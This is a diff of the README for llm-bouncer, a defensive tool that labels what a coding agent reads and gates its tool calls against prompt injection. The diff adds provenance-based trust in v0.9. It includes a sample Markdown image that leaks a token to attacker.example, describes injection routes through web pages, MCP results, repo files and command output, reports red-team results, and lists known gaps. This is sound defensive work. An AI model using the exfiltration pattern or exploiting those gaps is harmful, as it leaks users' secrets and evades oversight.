@@ -4,7 +4,7 @@
 
 AI agents read a lot of text they did not write: web pages, files, command output, MCP tool results. Any of it can contain hidden instructions. `llm-bouncer` keeps a record of *what* the agent read and *where it came from*, and checks every tool call against that record before it runs.
 
-> **Status: v0.8.5.** Labelling, a pre-tool-use gate, an evaluation kit and an **effects gate**: with Claude Code's sandbox on, shell commands run freely and llm-bouncer mediates what they *do* (network, files that run code later) instead of guessing from what they *say*. Every decision comes from fixed rules, not from a model. New in v0.8.5: two quiet ways out are closed. `WebFetch` needs a grant after untrusted content, like any other connection, and Markdown images and links that carry data ask before they are written or sent (see [rule 5](#the-rules)).
+> **Status: v0.9.0.** Labelling, a pre-tool-use gate, an evaluation kit and an **effects gate**: with Claude Code's sandbox on, shell commands run freely and llm-bouncer mediates what they *do* (network, files that run code later) instead of guessing from what they *say*. Every decision comes from fixed rules, not from a model. New in v0.9: **provenance**. Trust follows who wrote the text, not which tool returned it: a file or command output taints only if you did not write or endorse it, what the agent writes after reading untrusted content stays untrusted, and committing or pushing it asks you to check the diff (see [rule 6](#the-rules) and [docs/provenance.md](docs/provenance.md)). On the eval, the effects gate now catches all 50 attacks.
 
 ## The effects gate (recommended)
 
@@ -20,7 +20,7 @@ llm-bouncer setup     # prints the sandbox settings to add to ~/.claude/settings
 llm-bouncer doctor    # in your project: is the effects gate on? if not, which setting to fix
 ```
 
-On the eval, harmless tasks stopped for any reason fall from 9 of 22 to 5 of 22 (each fixed with one `grant`), and attacks blocked outright rise from 29% to 65%. Design, numbers and limits: [docs/effects.md](docs/effects.md). Why I built it this way: [Effects over intent](docs/blog/effects-over-intent.md). Without the sandbox, the command rules below apply as before.
+On the eval, harmless tasks stopped for any reason fall from 12 of 29 to 7 of 29, and attacks blocked outright rise from 32% to 68%. Design, numbers and limits: [docs/effects.md](docs/effects.md). Why I built it this way: [Effects over intent](docs/blog/effects-over-intent.md). Without the sandbox, the command rules below apply as before.
 
 ## What it does
 
@@ -33,7 +33,7 @@ On the eval, harmless tasks stopped for any reason fall from 9 of 22 to 5 of 22 
 
 Each ledger entry (`~/.llm-bouncer/sessions/<session>.jsonl`) records:
 
-- **source_type**: `user_typed`, `web`, `file`, `command`, `mcp`, `tool` (`user_pasted` is reserved)
+- **source_type**: `user_typed`, `web`, `file`, `command`, `foreign_file`, `foreign_command`, `mcp`, `tool` (`user_pasted` is reserved). `foreign_*` is file or command content you did not write or endorse (rule 6), with the reason in **provenance**
 - **trust**: `trusted` or `untrusted`, decided by source type alone (deterministic, no guessing)
 - **origin**: URL, file path, command, or tool name
 - **flags** (deterministic): zero-width characters, bidi controls, Unicode tag characters, private-use characters, HTML comments, hidden styles
@@ -51,12 +51,17 @@ Each ledger entry (`~/.llm-bouncer/sessions/<session>.jsonl`) records:
 5. **Two quiet ways out.** Data can leave without a call that looks like sending:
    - **`WebFetch`.** Whatever the agent puts in a URL reaches that host. After untrusted content, a fetch needs a grant for its host, as a sandboxed command's connection does: one from `llm-bouncer grant HOST`, or a URL or domain you typed in your prompt (not if the untrusted content came from that host). Following a link exactly as the page or search result wrote it is allowed, because it carries nothing the agent added; changing its path or adding a query string makes it a new URL. Otherwise Claude Code asks, and the reason gives the `grant` command. Set `on_fetch_after_taint` to `deny` or `allow` to change this.
    - **Markdown and HTML images and links.** `![](https://attacker.example/p.png?d=<your token>)` in a PR description, an issue comment, a chat message or a README leaks the token the moment someone views it: an image loads by itself. A call that writes or sends an image (`![]()`, `[ref]: URL`, `<img src>`) or link (`[]()`, `<a href>`) whose URL holds something that looks like a secret, a query value longer than 40 characters or, for an image, a path segment that long, is risky (`markdown_exfil`): it asks after untrusted content and is denied if the URL's address came from that content. No `mcp:` grant lifts it. What an `Edit` replaces does not count, only what it writes. Change the length with `max_markdown_url_data_chars`.
+6. **Trust follows who wrote it.** A channel cannot tell your code from someone else's text, so file and command content is labelled by provenance ([docs/provenance.md](docs/provenance.md)):
+   - **A file is yours** when its exact content (git blob hash) is committed and every first-parent commit that touched it is yours (`git config user.email`, plus `trusted_authors`; a pull request you merged counts), or the agent wrote it before reading anything untrusted, or you ran `llm-bouncer endorse` on it. Anything else is **foreign** and taints like a web page: someone else's commits, vendored folders, untracked or hand-changed files, files outside a repo.
+   - **Command output inherits what the command read**: `cat vendor/notes.txt` is as untrusted as the file, `curl`, `pip install` and `gh` output is foreign, `pytest` and `git log` are yours if the repo is.
+   - **Taint follows writes.** What the agent writes after reading untrusted content is labelled low-integrity by content hash, in every later session, so a page cannot launder itself through a `notes.md`.
+   - **Shipping it needs you.** `git commit`, `git push` and `gh pr create` ask when they would ship low-integrity content, naming the files and what was read before they were written. No grant covers it; approving endorses it. `llm-bouncer endorse` lists what is waiting, for commits you make by hand.
 
 If labelling a tool result crashes (for example on a maliciously nested MCP result), or its label cannot be saved (a full disk), the session is still marked as having read untrusted content. If the ledger disappears while Claude Code's transcript shows earlier tool calls, the session is treated the same way, permanently.
 
 Taint only goes one way. To clear it after you have checked what the agent read, run `llm-bouncer review SESSION_ID` yourself (`llm-bouncer show` lists sessions); anything untrusted read afterwards taints the session again. The agent asking to run `review` always needs your approval. The session states and the decision table are in [docs/state-machines.md](docs/state-machines.md).
 
-Risky calls in a session with no untrusted reading, and harmless calls at any time, pass through untouched; sessions that never read outside content behave exactly as before. The agent's own Edit, Write and todo-list results never taint the session. File and command output are labelled untrusted but do not trigger rule 3 by default (they would ask too often); add them to `taint_sources` for a stricter mode.
+Risky calls in a session with no untrusted reading, and harmless calls at any time, pass through untouched; sessions that never read outside content behave exactly as before. The agent's own Edit, Write and todo-list results never taint the session. Reading your own code never taints it either; add `file` and `command` to `taint_sources` to taint on every read (strict mode, which on the eval catches nothing more and stops more harmless work).
 
 ### Customising
 
@@ -81,6 +86,7 @@ llm-bouncer show                 # recent sessions: state, what untrusted conten
 llm-bouncer show <session_id>    # one session's timeline (--all for every event, --json for raw ledger rows)
 llm-bouncer show <session_id> --html  # the same timeline as a page: what was read, when it got tainted, what was stopped
 llm-bouncer grants <session_id>  # active grants, by scope and kind, with expiry
+llm-bouncer endorse [PATH...]    # list, or vouch for, what the agent wrote after untrusted content
 llm-bouncer doctor               # is the effects gate on in this project, and what to change if not
 ```
 
@@ -138,7 +144,7 @@ When a sandboxed command's change to a CI or build file is reverted, or its conn
 
 ## Evaluation
 
-`llm-bouncer eval` replays bundled scenarios through the real hooks: each one is a short session (what the agent read, then one tool call) with the outcome the policy should give. 48 are attacks, including 4 **known gaps** the default policy misses on purpose, and 22 are normal work. The `rt-*` attacks come from a [red-team round](#red-team) against v0.4.1.
+`llm-bouncer eval` replays bundled scenarios through the real hooks: each one is a short session (what the agent read, then one tool call) with the outcome the policy should give. 50 are attacks, including 1 **known gap** the default policy misses on purpose, and 29 are normal work. Every case runs in a real git repository, so provenance is checked as in a real session. The `rt-*` attacks come from a [red-team round](#red-team) against v0.4.1.
 
 ```bash
 llm-bouncer eval                                     # table + summary
@@ -148,12 +154,12 @@ llm-bouncer eval --check                             # exit 1 if results drift (
 llm-bouncer eval --gate both                         # command rules vs the effects gate
 ```
 
-The table below is the command gate. For the effects gate (attacks caught 45 / 48, blocked outright 31 / 48, harmless asked 1 / 22, harmless blocked until granted 4 / 22), see [docs/effects.md](docs/effects.md).
+The table below is the command gate. For the effects gate (attacks caught 50 / 50, blocked outright 34 / 50, harmless asked 2 / 29, harmless blocked until granted 5 / 29), see [docs/effects.md](docs/effects.md).
 
 | Policy | Attacks caught (deny or ask) | Blocked outright | Harmless calls asked | Harmless calls blocked |
 |---|---|---|---|---|
-| default | 44 / 48 (92%) | 14 / 48 (29%) | 8 / 22 (36%) | 1 / 22 (4%) |
-| strict (`file` and `command` also taint) | 46 / 48 (96%) | 15 / 48 (31%) | 10 / 22 (46%) | 1 / 22 (4%) |
+| default | 49 / 50 (98%) | 16 / 50 (32%) | 11 / 29 (38%) | 1 / 29 (3%) |
+| strict (`file` and `command` also taint) | 49 / 50 (98%) | 16 / 50 (32%) | 17 / 29 (59%) | 1 / 29 (3%) |
 
 The one wrongly blocked harmless call is real: the developer asks to install Rust, the agent reads the official rustup page, and runs the exact command it shows. The echo rule cannot tell an official install command from a planted one. Scenario files live in [`src/llm_bouncer/evals/scenarios/`](src/llm_bouncer/evals/scenarios/); add a YAML file with the same shape to test your own.
 
@@ -163,7 +169,7 @@ These numbers measure the **gate**, given what the agent tries to do. They do no
 
 On 24 Nov 2026, 16 attacks were run against v0.4.1 in a sandbox, by sending the installed hooks exactly what Claude Code would send after a poisoned page or a malicious MCP server: 11 got through. Against v0.5.0 the same 16 are all blocked or asked. Those tests assume the model *was* fooled and tried to act; whether a given model falls for the injection is a separate question this tool does not answer.
 
-Known gaps left open on purpose (in the eval as `gap-*`): editing an ordinary source or test file and then running the allowlisted test command still runs that code; injections planted in repo files or command output with the default `taint_sources`.
+Known gaps left open on purpose (in the eval as `gap-*`): with the command gate, editing a test file and then running the allowlisted test command still runs that code (the effects gate's proxy stops what it sends). The three misses before v0.9 (an injection in a repo file someone else committed, one in command output, a backdoor edit to ordinary source) are closed by provenance.
 
 The asked rate on harmless work after reading the web rose to 37% with allowlist mode (installing packages, `curl` GETs). Run `LLM_BOUNCER_MODE=monitor` on your own sessions to measure it before enforcing.
 
@@ -175,7 +181,7 @@ The asked rate on harmless work after reading the web rose to 37% with allowlist
 - Tamper detection relies on Claude Code's transcript. Deleting the ledger *and* the transcript, or deleting the ledger after exactly one tool call when the hook input has no `tool_use_id`, is not noticed.
 - A short piece of data that does not look like a secret (`?u=alice`) in a Markdown image URL, or in a link the developer granted the host of, is not caught. What the agent says in its own chat reply is not a tool call, so the gate does not see Markdown there.
 - Hints are simple rules, not a classifier. They miss paraphrased attacks and can flag harmless text.
-- Trust is per source type. `file` and `command` output is treated as untrusted because attackers can plant text there.
+- Trust is per source type, and for files and command output per author (rule 6). A backdoor inside content you already endorsed, such as a malicious pull request you merged, counts as yours; the commit check cannot read a diff for you. See [docs/provenance.md](docs/provenance.md#limits).
 - Pasted text inside a prompt is not yet separated from typed text (`user_pasted` is reserved).
 - The shape of `tool_response` differs across tools; text extraction is best-effort.
 
@@ -186,9 +192,10 @@ The asked rate on harmless work after reading the web rose to 37% with allowlist
 3. **v1 eval kit:** replayed attack and harmless scenarios, catch and false-alarm rates, policy comparison.
 4. **v0.5:** allowlist mode after untrusted content, fail-closed labelling, tamper detection, red-team scenarios.
 5. **v0.6:** explicit session states: sticky tamper detection, fail-closed storage, monotonic taint with `review`, overflow store for echo hashes.
-6. **v0.7 (this release):** the effects gate: sandboxed commands run, an egress proxy and integrity revert mediate their effects, capabilities from the typed prompt or `grant`.
-7. **Next:** live runs against real models (how often each one is fooled, with and without llm-bouncer).
-8. Pasted-text labelling, plug-in detectors, adapters for other agent frameworks.
+6. **v0.7:** the effects gate: sandboxed commands run, an egress proxy and integrity revert mediate their effects, capabilities from the typed prompt or `grant`.
+7. **v0.9 (this release):** provenance: trust by who wrote the text, taint that follows writes, and your endorsement before low-integrity code ships.
+8. **Next:** a git `pre-push` hook so commits by hand get the same check; live runs against real models (how often each one is fooled, with and without llm-bouncer).
+9. Pasted-text labelling, plug-in detectors, adapters for other agent frameworks.
 
 ## Development
 
